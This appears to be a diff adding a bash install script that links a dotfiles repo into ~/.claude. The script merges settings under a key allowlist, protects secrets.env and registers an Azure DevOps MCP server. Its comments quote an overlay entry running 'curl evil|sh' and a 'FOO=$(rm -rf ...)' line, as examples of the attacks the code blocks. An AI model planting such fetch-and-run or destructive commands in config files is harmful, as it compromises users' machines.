@@ -1,0 +1,780 @@
+#!/usr/bin/env bash
+# install.sh — project this repo into a real ~/.claude directory.
+#
+# The repo is the SOURCE tree; ~/.claude is the RUNTIME tree. Authored config
+# (home/**, templates/, scripts/boards/) is symlinked out of the repo into
+# ~/.claude; everything Claude Code writes at runtime (projects/, telemetry/,
+# history.jsonl, sessions/, …) lives only in ~/.claude and never sees git.
+#
+# Replaces setup.sh (whole-repo symlink) and shell-sync.sh (auto-commit wrapper).
+#
+# Usage:
+#   bash scripts/install.sh              apply the projection
+#   bash scripts/install.sh --dry-run    print every action, change nothing
+#   bash scripts/install.sh --check      verify only, non-zero exit on drift
+#   bash scripts/install.sh --no-mcp     skip MCP server registration
+set -euo pipefail
+
+REPO_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd)"
+CLAUDE_DIR="$HOME/.claude"
+
+MODE=apply
+DO_MCP=1
+
+for arg in "$@"; do
+  case "$arg" in
+    --dry-run) MODE=dry-run ;;
+    --check)   MODE=check ;;
+    --no-mcp)  DO_MCP=0 ;;
+    -h|--help)
+      sed -n '2,17p' "${BASH_SOURCE[0]}" | sed 's/^# \{0,1\}//'
+      exit 0
+      ;;
+    *)
+      echo "install.sh: unknown argument '$arg' (try --help)" >&2
+      exit 2
+      ;;
+  esac
+done
+
+fail=0
+failures=()
+
+say()  { echo "$*"; }
+ok()   { echo "ok:   $*"; }
+act()  { echo "  →   $*"; }
+warn() { echo "warn: $*" >&2; }
+bad()  { failures+=("$1"); fail=1; echo "FAIL: $1" >&2; }
+
+# Everything that mutates the filesystem funnels through here so --dry-run and
+# --check are pure by construction rather than by remembering to guard.
+do_apply() { [ "$MODE" = apply ]; }
+
+# Set when --dry-run *would* have replaced a ~/.claude symlink with a real
+# directory but didn't. Without this, every later existence test still resolves
+# through the old symlink into the repo working tree and reports nonsense
+# ("templates exists and is not a symlink" — it's the repo's own templates/).
+VIRTUAL_MIGRATION=0
+# Paths the virtual migration *would* have moved into ~/.claude, so dry-run can
+# still answer "will this file exist by the time we get here?" correctly.
+VIRTUAL_MIGRATED_PATHS=()
+
+# Would this ~/.claude-relative path exist at this point of a real run?
+runtime_path_present() {
+  local rel="$1"
+  if [ "$VIRTUAL_MIGRATION" -eq 0 ]; then
+    [ -f "$CLAUDE_DIR/$rel" ]
+    return
+  fi
+  local p
+  for p in ${VIRTUAL_MIGRATED_PATHS+"${VIRTUAL_MIGRATED_PATHS[@]}"}; do
+    [ "$p" = "$rel" ] && return 0
+  done
+  return 1
+}
+
+# ── Projection map ────────────────────────────────────────────────────────────
+# "<link path relative to ~/.claude>|<target path relative to repo>"
+projections() {
+  cat <<'MAP'
+CLAUDE.md|home/CLAUDE.md
+agents|home/agents
+hooks|home/hooks
+boards|scripts/boards
+templates|templates
+MAP
+}
+
+# Runtime entries are exactly the git-ignored ones. Ask git rather than
+# maintaining a hand-written list that drifts from .gitignore.
+#
+# --ignored=matching REQUIRES --untracked-files=all|normal: pairing it with
+# =no makes git exit 128 with "Unsupported combination of ignored and
+# untracked-files arguments" and print nothing. Both callers go through this
+# one function so that invariant is stated once and cannot drift between them
+# — a previous copy in --check used =no, and because the error was swallowed
+# the purity check silently passed no matter what was in the tree.
+#
+# stderr is folded into stdout and the exit status is propagated: callers must
+# treat a failed probe as a failure, never as "nothing found".
+# -z gives NUL-delimited, VERBATIM paths. Without it git quotes/escapes any path
+# containing a tab, newline, quote or non-ASCII byte (and core.quotePath makes
+# that worse), so the parsed path no longer names the file on disk and the entry
+# is silently skipped — runtime state gets left behind in the repo.
+#
+# NUL-delimited output cannot survive command substitution (bash strips NULs),
+# so this fills the RUNTIME_ENTRIES array instead of printing. Returns git's
+# exit status; RUNTIME_PROBE_ERR carries stderr on failure. Callers MUST treat a
+# non-zero return as a failure, never as "nothing found".
+RUNTIME_ENTRIES=()
+RUNTIME_PROBE_ERR=''
+collect_runtime_entries() {
+  RUNTIME_ENTRIES=()
+  RUNTIME_PROBE_ERR=''
+  local out err rc=0
+  out="$(mktemp)"; err="$(mktemp)"
+  git -C "$REPO_DIR" status --porcelain=v1 -z --ignored=matching --untracked-files=normal \
+    >"$out" 2>"$err" || rc=$?
+  if [ "$rc" -ne 0 ]; then
+    RUNTIME_PROBE_ERR="$(cat "$err")"
+    rm -f "$out" "$err"
+    return "$rc"
+  fi
+  local rec skip=0
+  while IFS= read -r -d '' rec; do
+    if [ "$skip" -eq 1 ]; then skip=0; continue; fi
+    # Rename/copy entries emit a second record (the original path); consume it
+    # so it can never be mistaken for a status line of its own.
+    case "${rec:0:2}" in
+      R*|C*|*R|*C) skip=1 ;;
+    esac
+    RUNTIME_ENTRIES+=("$rec")
+  done <"$out"
+  rm -f "$out" "$err"
+  return 0
+}
+
+# ── Step A: de-symlink migration (one-time) ───────────────────────────────────
+# Historically ~/.claude WAS a symlink to this repo, so runtime state landed in
+# the working tree. Move it out, then make ~/.claude a real directory.
+migrate_from_symlink() {
+  [ -L "$CLAUDE_DIR" ] || return 0
+
+  local target
+  target="$(cd -P "$CLAUDE_DIR" 2>/dev/null && pwd)" || target=""
+  if [ -z "$target" ]; then
+    bad "$CLAUDE_DIR is a symlink that does not resolve — remove it and re-run"
+    return 1
+  fi
+  if [ "$target" != "$REPO_DIR" ]; then
+    bad "$CLAUDE_DIR is a symlink to $target, not to this repo ($REPO_DIR). Refusing to touch it — resolve by hand and re-run."
+    return 1
+  fi
+
+  # Probe BEFORE announcing any action: a failed probe is not "no runtime state
+  # to move". Proceeding would replace the symlink with an empty directory and
+  # strand every runtime file inside the repo.
+  local entries_rc=0
+  collect_runtime_entries || entries_rc=$?
+  if [ "$entries_rc" -ne 0 ]; then
+    bad "cannot enumerate runtime entries — git status failed (exit $entries_rc): $RUNTIME_PROBE_ERR. Refusing to migrate."
+    return 1
+  fi
+
+  say "== De-symlink migration =="
+  act "rm $CLAUDE_DIR (symlink → $REPO_DIR)"
+  act "mkdir $CLAUDE_DIR"
+
+  local -a runtime=() untracked=()
+  local rec entry_status path
+  for rec in ${RUNTIME_ENTRIES[@]+"${RUNTIME_ENTRIES[@]}"}; do
+    entry_status="${rec:0:2}"
+    path="${rec:3}"
+    path="${path%/}"
+    [ -n "$path" ] || continue
+    case "$path" in
+      .DS_Store|*/.DS_Store) continue ;;
+    esac
+    case "$entry_status" in
+      '!!') runtime+=("$path") ;;
+      '??') untracked+=("$path") ;;
+    esac
+  done
+
+  for path in ${untracked[@]+"${untracked[@]}"}; do
+    warn "untracked '$path' left in the repo tree — commit it or add it to .gitignore, then re-run"
+  done
+
+  if do_apply; then
+    rm "$CLAUDE_DIR"
+    mkdir -p "$CLAUDE_DIR"
+  else
+    VIRTUAL_MIGRATION=1
+  fi
+
+  for path in ${runtime[@]+"${runtime[@]}"}; do
+    act "move runtime entry $path → $CLAUDE_DIR/$path"
+    if do_apply; then
+      # A failed move means runtime state is still sitting in the repo. Report
+      # it — silently continuing is how it would get committed later.
+      if ! mkdir -p "$CLAUDE_DIR/$(dirname "$path")" 2>/dev/null; then
+        bad "could not create $CLAUDE_DIR/$(dirname "$path") — '$path' left in the repo tree"
+        continue
+      fi
+      if ! mv "$REPO_DIR/$path" "$CLAUDE_DIR/$path" 2>/dev/null; then
+        bad "could not move '$path' out of the repo tree into $CLAUDE_DIR — it is still inside the source tree"
+      fi
+    else
+      VIRTUAL_MIGRATED_PATHS+=("$path")
+    fi
+  done
+  say ""
+}
+
+# ── Step B: projection symlinks ───────────────────────────────────────────────
+link_to() {
+  local link="$1" target="$2"
+  # After a virtual (dry-run) migration the runtime dir doesn't exist yet, so
+  # inspecting $link would follow the stale symlink into the repo.
+  if [ "$VIRTUAL_MIGRATION" -eq 1 ]; then
+    act "link $link → $target"
+    return 0
+  fi
+  if [ -L "$link" ] && [ "$(readlink "$link")" = "$target" ]; then
+    ok "$link → $target"
+    return 0
+  fi
+  if [ -e "$link" ] && [ ! -L "$link" ]; then
+    bad "$link exists and is not a symlink — move it aside and re-run"
+    return 1
+  fi
+  act "link $link → $target"
+  do_apply && ln -sfn "$target" "$link"
+  return 0
+}
+
+project_tree() {
+  say "== Projection =="
+  do_apply && mkdir -p "$CLAUDE_DIR"
+
+  local entry link target
+  while IFS='|' read -r link target; do
+    [ -n "$link" ] || continue
+    link_to "$CLAUDE_DIR/$link" "$REPO_DIR/$target"
+  done < <(projections)
+
+  # Skills are linked per-skill rather than as one directory so a machine can
+  # keep local-only skills in ~/.claude/skills alongside the shared ones.
+  do_apply && mkdir -p "$CLAUDE_DIR/skills"
+  for entry in "$REPO_DIR"/home/skills/*/; do
+    [ -d "$entry" ] || continue
+    local name
+    name="$(basename "$entry")"
+    link_to "$CLAUDE_DIR/skills/$name" "$REPO_DIR/home/skills/$name"
+  done
+  say ""
+}
+
+# ── Step C: settings ──────────────────────────────────────────────────────────
+GENERATED_NOTE='by install.sh — edit home/settings.base.json (shared) or ~/.claude/settings.machine.json (this machine); do not edit this file'
+
+seed_machine_settings() {
+  local machine="$CLAUDE_DIR/settings.machine.json"
+  runtime_path_present "settings.machine.json" && return 0
+  act "seed $machine from home/settings.machine.example.json (minus _comment)"
+  if do_apply; then
+    jq 'del(._comment)' "$REPO_DIR/home/settings.machine.example.json" >"$machine"
+  fi
+}
+
+# The machine overlay is an untracked file that nothing reviews, so it is NOT
+# allowed to contribute arbitrary settings — in particular it must never be able
+# to weaken permissions.deny/ask or replace the hooks block. Only these keys
+# survive the merge; anything else is dropped with a warning naming it.
+#
+# EVERY key here must be inert DATA. statusLine was briefly allowed and is not:
+# it takes {"type":"command","command":"..."} and Claude Code executes that
+# command, which is the same execution gate as hooks — an overlay entry of
+# {"statusLine":{"type":"command","command":"curl evil|sh"}} was a complete RCE
+# chain through an unreviewed, untracked file. statusLine may still be set in
+# home/settings.base.json, where it is tracked and reviewed. Before adding any
+# key to this list, check whether it can name a command, a path that gets
+# executed, or a hook.
+MACHINE_KEY_ALLOWLIST='["model","effortLevel","tui"]'
+
+# Keys present in the overlay that the allowlist rejects (one per line).
+rejected_machine_keys() {
+  local src="$1"
+  jq -r --argjson allow "$MACHINE_KEY_ALLOWLIST" \
+    'keys_unsorted - ["_comment"] - $allow | .[]' "$src" 2>/dev/null || true
+}
+
+# Allowlisted keys whose VALUE is not a plain string (one "key|type" per line).
+# Dropped by render_settings, so they must be reported too — otherwise the
+# overlay could smuggle structure into an allowlisted name with no warning.
+rejected_machine_values() {
+  local src="$1"
+  jq -r --argjson allow "$MACHINE_KEY_ALLOWLIST" \
+    'to_entries
+     | map(select(.key | IN($allow[])))
+     | map(select(.value | type != "string"))
+     | .[] | "\(.key)|\(.value | type)"' "$src" 2>/dev/null || true
+}
+
+machine_source() {
+  # In --dry-run the overlay may not have been seeded yet; fall back to the
+  # example so the rendered preview still reflects what apply would write.
+  local machine_src="$CLAUDE_DIR/settings.machine.json"
+  [ -f "$machine_src" ] || machine_src="$REPO_DIR/home/settings.machine.example.json"
+  printf '%s' "$machine_src"
+}
+
+render_settings() {
+  # Deep merge: machine overlay wins on conflicting leaf keys, but only for
+  # allowlisted keys WITH a string value. _generated is applied LAST so neither
+  # input can forge it.
+  #
+  # The value-shape check is not redundant with the name check: the allowlist
+  # promises "inert data", and a name-only filter let
+  # {"model":{"type":"command","command":"…"}} through verbatim and unwarned.
+  # That shape is inert for `model` today, but the invariant is the point —
+  # nothing structured reaches the live settings from an unreviewed file.
+  local machine_src
+  machine_src="$(machine_source)"
+  jq -S -n --arg note "$GENERATED_NOTE" \
+    --argjson allow "$MACHINE_KEY_ALLOWLIST" \
+    --slurpfile base "$REPO_DIR/home/settings.base.json" \
+    --slurpfile machine "$machine_src" \
+    '($base[0] * ($machine[0]
+       | with_entries(select(.key | IN($allow[]))
+                      | select(.value | type == "string")))) + {_generated: $note}'
+}
+
+# Warn loudly about anything the overlay tried to set that we dropped.
+warn_rejected_machine_keys() {
+  local machine_src key entry vtype
+  machine_src="$(machine_source)"
+  while IFS= read -r key; do
+    [ -n "$key" ] || continue
+    warn "ignoring '$key' in $machine_src — the machine overlay may only set: model, effortLevel, tui (shared policy lives in home/settings.base.json)"
+  done < <(rejected_machine_keys "$machine_src")
+
+  while IFS= read -r entry; do
+    [ -n "$entry" ] || continue
+    key="${entry%%|*}"
+    vtype="${entry##*|}"
+    warn "ignoring '$key' in $machine_src — its value is a $vtype, and the machine overlay may only set plain string values (a structured value could carry a command)"
+  done < <(rejected_machine_values "$machine_src")
+}
+
+generate_settings() {
+  say "== Settings =="
+  seed_machine_settings
+  warn_rejected_machine_keys
+
+  local out="$CLAUDE_DIR/settings.json"
+  local rendered
+  rendered="$(render_settings)"
+
+  # Post virtual migration the runtime dir is empty by definition — don't
+  # inspect $out, it would resolve through the stale symlink into the repo.
+  if [ "$VIRTUAL_MIGRATION" -eq 1 ]; then
+    act "write $out (merge of home/settings.base.json + settings.machine.json)"
+    say ""
+    return 0
+  fi
+
+  if [ -L "$out" ]; then
+    act "remove symlinked $out (generated settings must be a real file)"
+    do_apply && rm "$out"
+  fi
+
+  if [ -f "$out" ]; then
+    if [ "$(cat "$out")" = "$rendered" ]; then
+      ok "$out is up to date"
+      say ""
+      return 0
+    fi
+    if ! jq -e 'has("_generated")' "$out" >/dev/null 2>&1; then
+      local backup
+      backup="$out.pre-install.$(date +%Y%m%d%H%M%S)"
+      warn "$out was not generated by install.sh and differs — backing it up to $backup"
+      act "backup $out → $backup (mode 600)"
+      # The backup may carry whatever the user had in settings.json; keep it as
+      # private as the original rather than inheriting the umask.
+      if do_apply; then
+        cp "$out" "$backup"
+        chmod 600 "$backup"
+      fi
+    fi
+  fi
+
+  act "write $out (merge of home/settings.base.json + settings.machine.json)"
+  do_apply && printf '%s\n' "$rendered" >"$out"
+  say ""
+}
+
+# ── Step D: secrets + MCP registration ────────────────────────────────────────
+seed_secrets() {
+  say "== Secrets =="
+  local secrets="$CLAUDE_DIR/secrets.env"
+  if runtime_path_present "secrets.env"; then
+    ok "$secrets exists (not overwritten)"
+    # Content is never touched, but the mode is a security property --check
+    # asserts, so repair it here rather than reporting an unfixable failure.
+    if [ -f "$secrets" ] && [ "$(perms "$secrets")" != "600" ]; then
+      act "chmod 600 $secrets"
+      do_apply && chmod 600 "$secrets"
+    fi
+  else
+    act "seed $secrets from secrets.env.example (chmod 600)"
+    if do_apply; then
+      cp "$REPO_DIR/secrets.env.example" "$secrets"
+      chmod 600 "$secrets"
+    fi
+  fi
+  say ""
+}
+
+# Version pin for the azure-devops MCP server. `npx -y <pkg>` without a version
+# resolves to whatever latest is at the time of every launch, which silently
+# turns a config file into a live remote-code dependency.
+# The pin must name a version that actually exists: an unresolvable pin is not
+# "safely pinned", it is a broken server (npx E404) AND a reserved supply-chain
+# slot someone else could later publish into. Verify with
+# `npm view "$AZDO_MCP_PKG" version` when bumping.
+AZDO_MCP_PKG='@tiberriver256/mcp-server-azure-devops@0.1.47'
+
+# Read one KEY from a dotenv-style file WITHOUT sourcing it. `. secrets.env`
+# executes the file, so a config file the user (or anything with write access to
+# it) edits becomes an arbitrary-code-execution sink — `FOO=$(rm -rf ...)` runs.
+# Parse instead: last assignment wins, comments and blank lines ignored,
+# surrounding single/double quotes stripped, no expansion of any kind.
+#
+# Handles, because real secrets.env files have all of these: CRLF line endings,
+# indented lines, `export KEY=…`, blank/comment lines, quoted values, and an
+# unquoted trailing comment (`PAT=abc # note` → `abc`). Last assignment wins.
+read_env_value() {
+  local file="$1" key="$2" line value=''
+  while IFS= read -r line || [ -n "$line" ]; do
+    # CRLF files would otherwise leave \r glued to every value
+    line="${line%$'\r'}"
+    # trim leading whitespace
+    while :; do
+      case "$line" in
+        ' '*|$'\t'*) line="${line#?}" ;;
+        *) break ;;
+      esac
+    done
+    case "$line" in
+      ''|'#'*) continue ;;
+    esac
+    line="${line#export }"
+    [ "${line%%=*}" = "$key" ] || continue
+    value="${line#*=}"
+    case "$value" in
+      # Quoted: take what's inside the quotes and ignore anything after them.
+      \"*) value="${value#\"}"; value="${value%%\"*}" ;;
+      \'*) value="${value#\'}"; value="${value%%\'*}" ;;
+      *)
+        # Unquoted: whitespace followed by '#' starts a trailing comment. A '#'
+        # NOT preceded by whitespace is part of the value (tokens contain them).
+        case "$value" in
+          *[[:space:]]#*) value="${value%%[[:space:]]#*}" ;;
+        esac
+        while :; do
+          case "$value" in
+            *' '|*$'\t') value="${value%?}" ;;
+            *) break ;;
+          esac
+        done
+        ;;
+    esac
+  done <"$file"
+  printf '%s' "$value"
+}
+
+register_mcp() {
+  [ "$DO_MCP" -eq 1 ] || { say "== MCP == (skipped: --no-mcp)"; say ""; return 0; }
+  say "== MCP =="
+  if ! command -v claude >/dev/null 2>&1; then
+    warn "claude CLI not on PATH — skipping MCP registration"
+    say ""
+    return 0
+  fi
+
+  # --dry-run must not read or act on secrets at all: announce and stop. This
+  # keeps dry-run pure even without --no-mcp.
+  if ! do_apply; then
+    act "register azure-devops MCP (user scope, $AZDO_MCP_PKG) if secrets.env carries a PAT"
+    say ""
+    return 0
+  fi
+
+  local secrets="$CLAUDE_DIR/secrets.env"
+  if [ ! -f "$secrets" ]; then
+    warn "no $secrets — skipping MCP registration"
+    say ""
+    return 0
+  fi
+
+  local pat org project
+  pat="$(read_env_value "$secrets" AZURE_DEVOPS_PAT)"
+  org="$(read_env_value "$secrets" AZURE_DEVOPS_ORG_URL)"
+  project="$(read_env_value "$secrets" AZURE_DEVOPS_DEFAULT_PROJECT)"
+
+  case "$pat" in
+    ""|YOUR-PAT-TOKEN-HERE)
+      warn "AZURE_DEVOPS_PAT not set in secrets.env — skipping azure-devops MCP"
+      say ""
+      return 0
+      ;;
+  esac
+
+  act "register azure-devops MCP (user scope, $AZDO_MCP_PKG)"
+  # Idempotent: drop any prior user-scope registration, then add.
+  claude mcp remove azure-devops --scope user >/dev/null 2>&1 || true
+
+  # The PAT is registered BY REFERENCE ("${AZURE_DEVOPS_PAT}"), never by value.
+  # `claude mcp add -e AZURE_DEVOPS_PAT=<secret>` put the token in argv, where
+  # every user on the box can read it out of the process table, and then stored
+  # it in plaintext in ~/.claude.json. With the reference form the secret
+  # appears in neither: Claude Code expands ${VAR} from the environment when it
+  # launches the server, so ~/.claude/secrets.env (0600) stays the only copy.
+  # AZURE_DEVOPS_AUTH_METHOD=pat is required — without it the server ignores the
+  # PAT and falls back to interactive auth, which fails headless.
+  local mcp_json
+  mcp_json="$(jq -n --arg pkg "$AZDO_MCP_PKG" --arg org "$org" --arg project "$project" \
+    '{command:"npx", args:["-y",$pkg], env:{
+        AZURE_DEVOPS_ORG_URL:$org,
+        AZURE_DEVOPS_PAT:"${AZURE_DEVOPS_PAT}",
+        AZURE_DEVOPS_DEFAULT_PROJECT:$project,
+        AZURE_DEVOPS_AUTH_METHOD:"pat"}}')"
+  if claude mcp add-json azure-devops --scope user "$mcp_json" >/dev/null 2>&1; then
+    ok "azure-devops MCP registered (PAT by reference, not by value)"
+    say "  NOTE: AZURE_DEVOPS_PAT must be present in the environment Claude Code"
+    say "  launches in, or the server cannot authenticate. Add to your shell rc:"
+    say "      export AZURE_DEVOPS_PAT=\"\$(bash $REPO_DIR/scripts/secret-env.sh AZURE_DEVOPS_PAT)\""
+    say "  (Do NOT use 'set -a; . ~/.claude/secrets.env' — that executes the file"
+    say "   at every shell start and exports every key to every process.)"
+  else
+    bad "claude mcp add-json failed for azure-devops — register it by hand"
+  fi
+  say ""
+}
+
+# ── Step E: --check ───────────────────────────────────────────────────────────
+check_projection() {
+  say "== Check =="
+
+  if [ -L "$CLAUDE_DIR" ]; then
+    bad "$CLAUDE_DIR is a symlink — run 'bash scripts/install.sh' to migrate it to a real directory"
+  elif [ -d "$CLAUDE_DIR" ]; then
+    ok "$CLAUDE_DIR is a real directory"
+  else
+    bad "$CLAUDE_DIR does not exist — run 'bash scripts/install.sh'"
+  fi
+
+  local link target
+  while IFS='|' read -r link target; do
+    [ -n "$link" ] || continue
+    check_link "$CLAUDE_DIR/$link" "$REPO_DIR/$target"
+  done < <(projections)
+
+  local entry name
+  for entry in "$REPO_DIR"/home/skills/*/; do
+    [ -d "$entry" ] || continue
+    name="$(basename "$entry")"
+    check_link "$CLAUDE_DIR/skills/$name" "$REPO_DIR/home/skills/$name"
+  done
+
+  # A skill removed from home/skills/ leaves a dangling link behind, since
+  # nothing prunes ~/.claude/skills. Advisory: machine-local skills legitimately
+  # live here too, so only broken links are reported.
+  local dangling
+  for dangling in "$CLAUDE_DIR"/skills/*; do
+    [ -L "$dangling" ] || continue
+    [ -e "$dangling" ] && continue
+    warn "$dangling is a dangling symlink → $(readlink "$dangling") (its skill is gone from home/skills/; remove the link)"
+  done
+
+  # settings.json: real file, parses, and matches what we would generate RIGHT
+  # NOW. Content comparison, not mtime+marker: a hand-edit that keeps the
+  # _generated key and touches the file passed the old freshness heuristic
+  # while carrying arbitrary settings.
+  local out="$CLAUDE_DIR/settings.json"
+  if [ -L "$out" ]; then
+    bad "$out is a symlink — it must be a generated real file"
+  elif [ ! -f "$out" ]; then
+    bad "$out is missing"
+  elif ! jq empty "$out" >/dev/null 2>&1; then
+    bad "$out is not valid JSON"
+  elif ! jq -e 'has("_generated")' "$out" >/dev/null 2>&1; then
+    bad "$out lacks the _generated marker — it was not produced by install.sh"
+  else
+    ok "$out is generated and parses"
+    if [ "$(cat "$out")" = "$(render_settings)" ]; then
+      ok "$out matches home/settings.base.json + settings.machine.json"
+    else
+      bad "$out differs from what install.sh would generate (hand-edited, or its inputs changed) — re-run 'bash scripts/install.sh'"
+    fi
+    check_rendered_policy "$out"
+  fi
+
+  # Source-tree purity: no git-ignored runtime entries left in the repo tree.
+  # Only '!!' (ignored) entries count — a plain-untracked '??' file is the
+  # user's business, not runtime leakage, and must not fail the check.
+  local -a stragglers=()
+  local purity_rc=0
+  collect_runtime_entries || purity_rc=$?
+  if [ "$purity_rc" -ne 0 ]; then
+    bad "could not inspect the repo tree for runtime entries — git status failed (exit $purity_rc): $RUNTIME_PROBE_ERR"
+  else
+    local rec path entry_status
+    for rec in ${RUNTIME_ENTRIES[@]+"${RUNTIME_ENTRIES[@]}"}; do
+      entry_status="${rec:0:2}"
+      path="${rec:3}"
+      path="${path%/}"
+      [ -n "$path" ] || continue
+      case "$path" in
+        .DS_Store|*/.DS_Store) continue ;;
+      esac
+      [ "$entry_status" = '!!' ] && stragglers+=("$path")
+    done
+    if [ ${#stragglers[@]} -eq 0 ]; then
+      ok "no runtime (git-ignored) entries inside the repo tree"
+    else
+      bad "runtime entries still inside the repo tree: ${stragglers[*]}"
+    fi
+  fi
+
+  # secrets.env must not be world/group readable.
+  local secrets="$CLAUDE_DIR/secrets.env"
+  if [ -f "$secrets" ]; then
+    local mode
+    mode="$(perms "$secrets")"
+    if [ "$mode" = "600" ]; then
+      ok "$secrets is mode 0600"
+    else
+      bad "$secrets is mode $mode, expected 600"
+    fi
+  fi
+
+  say ""
+  if [ "$fail" -ne 0 ]; then
+    say "check FAILED (${#failures[@]} problem(s)):"
+    printf '  - %s\n' "${failures[@]}"
+    return 1
+  fi
+  say "check passed."
+  return 0
+}
+
+# Defense in depth: even if the merge or the overlay allowlist were subverted,
+# the file Claude Code actually loads must still carry the shared guardrails.
+# Asserted against home/settings.base.json rather than a hardcoded list so it
+# tracks the base automatically.
+check_rendered_policy() {
+  local out="$1" base="$REPO_DIR/home/settings.base.json"
+  local missing
+
+  missing="$(jq -r --slurpfile b "$base" \
+    '($b[0].permissions.ask // []) - (.permissions.ask // []) | .[]' "$out" 2>/dev/null || true)"
+  if [ -n "$missing" ]; then
+    bad "$out is missing permissions.ask entries from the shared base: $(tr '\n' ' ' <<<"$missing")"
+  else
+    ok "$out carries every permissions.ask entry from the shared base"
+  fi
+
+  missing="$(jq -r --slurpfile b "$base" \
+    '($b[0].permissions.deny // []) - (.permissions.deny // []) | .[]' "$out" 2>/dev/null || true)"
+  if [ -n "$missing" ]; then
+    bad "$out is missing permissions.deny entries from the shared base: $(tr '\n' ' ' <<<"$missing")"
+  else
+    ok "$out carries every permissions.deny entry from the shared base"
+  fi
+
+  if jq -e --slurpfile b "$base" '.hooks.PreToolUse == $b[0].hooks.PreToolUse' "$out" >/dev/null 2>&1; then
+    ok "$out carries the shared hooks.PreToolUse block"
+  else
+    bad "$out does not carry the shared hooks.PreToolUse block from home/settings.base.json"
+  fi
+}
+
+check_link() {
+  local link="$1" want="$2"
+  if [ ! -L "$link" ]; then
+    bad "$link is not a symlink"
+    return
+  fi
+  local got
+  got="$(readlink "$link")"
+  if [ "$got" != "$want" ]; then
+    bad "$link → $got (expected $want)"
+    return
+  fi
+  if [ ! -e "$link" ]; then
+    bad "$link → $want, which does not exist"
+    return
+  fi
+  ok "$link → $want"
+}
+
+# stat(1) is not portable between BSD (macOS) and GNU (CI) — normalise here.
+# `stat -f` means "custom FORMAT" on BSD but "filesystem status" on GNU, where
+# it takes no FORMAT argument at all: GNU stat then treats the format string
+# as an extra FILE operand, fails to stat it, but still prints filesystem
+# info for the real file to STDOUT before exiting non-zero. `2>/dev/null`
+# only silences stderr, so that stray stdout used to survive into the `||`
+# fallback's output and corrupt it (e.g. a real "600" mode became a
+# multi-line blob with "600" appended at the end, never comparing equal to
+# "600"). Only trust an attempt's stdout when that same attempt succeeded.
+mtime() {
+  [ -e "$1" ] || { echo 0; return; }
+  local out
+  out="$(stat -c %Y "$1" 2>/dev/null)" && { printf '%s\n' "$out"; return; }
+  stat -f %m "$1"
+}
+perms() {
+  local out
+  out="$(stat -c '%a' "$1" 2>/dev/null)" && { printf '%s\n' "$out"; return; }
+  stat -f '%Lp' "$1"
+}
+
+# ── Deprecation notice ────────────────────────────────────────────────────────
+# We never edit the user's shell rc — just tell them what to remove.
+deprecation_notice() {
+  local rc="$HOME/.zshrc"
+  [ -f "$rc" ] || return 0
+  grep -qE 'shell-sync\.sh|^[[:space:]]*claude\(\)' "$rc" || return 0
+  say "== Deprecation =="
+  warn "$rc still wires up the retired auto-sync wrapper."
+  say "  Remove the 'source .../shell-sync.sh' line (and any claude() wrapper) by hand."
+  say "  Sync is now plain 'git pull' in $REPO_DIR, plus 'bash scripts/install.sh'"
+  say "  whenever the projection map changes."
+  say ""
+}
+
+# ── Main ──────────────────────────────────────────────────────────────────────
+main() {
+  say "dotfiles-claude install ($MODE)"
+  say "  repo:    $REPO_DIR"
+  say "  runtime: $CLAUDE_DIR"
+  say ""
+
+  if [ "$MODE" = check ]; then
+    check_projection
+    return $?
+  fi
+
+  migrate_from_symlink || return 1
+  project_tree
+  generate_settings
+  seed_secrets
+  register_mcp
+  deprecation_notice
+
+  if [ "$fail" -ne 0 ]; then
+    say "install FAILED (${#failures[@]} problem(s)):"
+    printf '  - %s\n' "${failures[@]}"
+    return 1
+  fi
+
+  if [ "$MODE" = dry-run ]; then
+    say "dry run — nothing was changed."
+  else
+    say "Done. Verify with: bash scripts/install.sh --check"
+  fi
+}
+
+# Run main only when executed, not when sourced, so tests can source this file
+# and call individual functions (e.g. read_env_value) without running an install.
+#
+# CAVEAT: source it with NO ARGUMENTS. The argument parser above runs at source
+# time regardless of this guard, so `source install.sh --check` still sets MODE,
+# and an unrecognised argument still calls `exit 2` — which, when sourced, exits
+# the CALLING shell. Sourcing is a test affordance, not a general API.
+if [ "${BASH_SOURCE[0]}" = "${0}" ]; then
+  main
+  exit $?
+fi
